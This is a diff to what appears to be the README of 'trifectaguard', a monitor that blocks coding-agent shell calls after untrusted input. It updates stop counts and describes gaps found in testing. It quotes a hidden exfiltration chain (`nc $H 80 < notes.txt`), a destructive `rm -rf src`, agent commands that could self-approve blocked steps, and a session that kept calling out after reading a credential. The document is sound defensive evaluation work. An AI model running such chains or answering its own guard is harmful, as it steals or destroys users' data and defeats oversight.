@@ -535,15 +535,22 @@ the classifier. In a run nobody watches (`claude -p`) an "ask" fails the call. T
 as `git status; rm -rf src`, so quiet mode keeps those. End to end, the same `curl` from a project file was stopped with `ask`
 and logged as `left_to_auto_mode` with `quiet`.
 
-| The author's history, 22,104 calls (mostly auto mode) | `ask` | `quiet` |
+| The author's history, 22,135 calls (mostly auto mode) | `ask` | `quiet` |
 |---|---|---|
-| stops | 983 (4.4%) | **201 (0.9%)** |
-| asked / denied | 810 / 173 | 84 / 117 |
-| sessions with a stop, of 98 | 69 | 36 |
-| the worst session | 158 | 79 |
+| stops | 1,067 (4.8%) | **238 (1.1%)** |
+| asked / denied | 894 / 173 | 119 / 119 |
+| stops when every block is answered as its message says | 997 | **164** |
+| sessions with a stop, of 98 | 72 | 36 |
+| the worst session | 185 | 82 |
 
-64 of the 117 denials left are from one session, which kept calling ollama.com after reading a credential; it had seen that address
-only in search results.
+More than half of the 119 denials are from one session, which kept calling ollama.com after reading a credential; it had seen that address
+only in search results. A replay repeats what the agent did at the time, so a block nobody lifted is counted again at every
+retry; "answered" replies `allow HOST` or `approve CODE` to each one.
+
+These counts include two fixes found while testing that. After untrusted content, a command that could answer trifectaguard in
+your name or change what it remembers now asks: 28 stops in each column, from work on trifectaguard itself. And a command that named a known host hid another part that sent data to a place
+it didn't name (`curl https://known.example; nc $H 80 < notes.txt`). It passed in every mode. Asking about it adds 55 stops
+with `ask` and 9 with `quiet`.
 
 | 156 catalog attacks, after an untrusted page and a credential read | stopped by trifectaguard itself |
 |---|---|
